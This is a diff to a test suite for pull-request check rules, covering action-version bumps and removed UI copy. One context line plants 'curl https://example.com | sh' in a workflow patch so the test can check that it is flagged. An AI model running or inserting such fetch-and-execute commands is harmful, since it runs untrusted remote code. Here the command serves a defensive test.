@@ -352,6 +352,11 @@ describe('pr_check_rules_advisory: rules that held wrongly are shown and counted
     const more = { ...bump, patch: `${bump.patch}\n+      - run: curl https://example.com | sh` }
     expect(onlyPinnedActionBumps([more])).toBe(false)
     expect(onlyPinnedActionBumps([bump, added('src/x.ts', ['x'])])).toBe(false)
+    // Re-sample (mushi-mushi #1350): a new major version (setup-java v4 to v6) is a change a person looks at.
+    const major = { ...bump, patch: bump.patch.replace('# v3.28.1', '# v4.0.0') }
+    expect(onlyPinnedActionBumps([major])).toBe(false)
+    const noComment = { ...bump, patch: bump.patch.replace(' # v3.28.1', '') }
+    expect(onlyPinnedActionBumps([noComment])).toBe(false)
     expect(evaluatePrCheck({ files: [bump], filesComplete: true, screens: none, policy }).outcome).toBe('hold')
   })
 })
@@ -380,5 +385,22 @@ describe('content facts: copy deleted with its file is noted, not held', () => {
   it('a legal or plan file deleted whole still holds', () => {
     expect(facts([deleted('src/content/legal/terms.md', ['Fees are $9 a month.'])]).status).toBe('fail')
     expect(facts([deleted('src/plans.ts', ['  reports: 50,'])]).status).toBe('fail')
+  })
+
+  // #1411's three remaining holds: a panel removed whole from a file the change keeps.
+  it('copy in a panel removed whole from a kept file is noted the same way', () => {
+    const panel = ['        {showSpend && (', '          <dl>', '            <dt>Mushi Mushi AI spend (30 days)</dt>', '            <dd>{spendText(card)}</dd>', '          </dl>', '        )}']
+    const cut: PrCheckFile = { filename: 'apps/admin/src/components/portfolio/PortfolioCardTile.tsx', status: 'modified', head: null, patch: [`@@ -112,${panel.length + 2} +111,2 @@`, '         )}', ...panel.map((l) => `-${l}`), '         <div className="mt-auto">'].join('\n') }
+    const item = facts([cut])
+    expect(item).toMatchObject({ status: 'pass', label: 'Content facts: 1 removed with deleted panel' })
+    expect(facts([cut, deleted('src/components/StageDrawer.tsx', ['  <p>No health checks in the last 14 days.</p>'])]).label).toBe('Content facts: 2 removed with deleted files and panels')
+    // Outside the pr_check_deleted_copy_note ring it holds, as before.
+    expect(facts([cut], false).status).toBe('fail')
+    // Beside a real change, the note names panels too.
+    const kept: PrCheckFile = { filename: 'src/pages/Health.tsx', status: 'modified', head: null, patch: '@@ -1,1 +1,1 @@\n-  <p>Error rate above 5%</p>\n+  <p>Error rate above the limit</p>' }
+    expect(facts([kept, cut]).detail).toContain('went with panels this change removes whole')
+    // Extracted into a new component with 30 days made 7 on the way: held.
+    const extracted: PrCheckFile = { filename: 'apps/admin/src/components/portfolio/SpendPanel.tsx', status: 'added', head: null, patch: [`@@ -0,0 +1,${panel.length} @@`, ...panel.map((l) => `+${l.replace('30 days', '7 days')}`)].join('\n') }
+    expect(facts([cut, extracted])).toMatchObject({ status: 'fail', label: 'Content facts: 1 changed' })
   })
 })
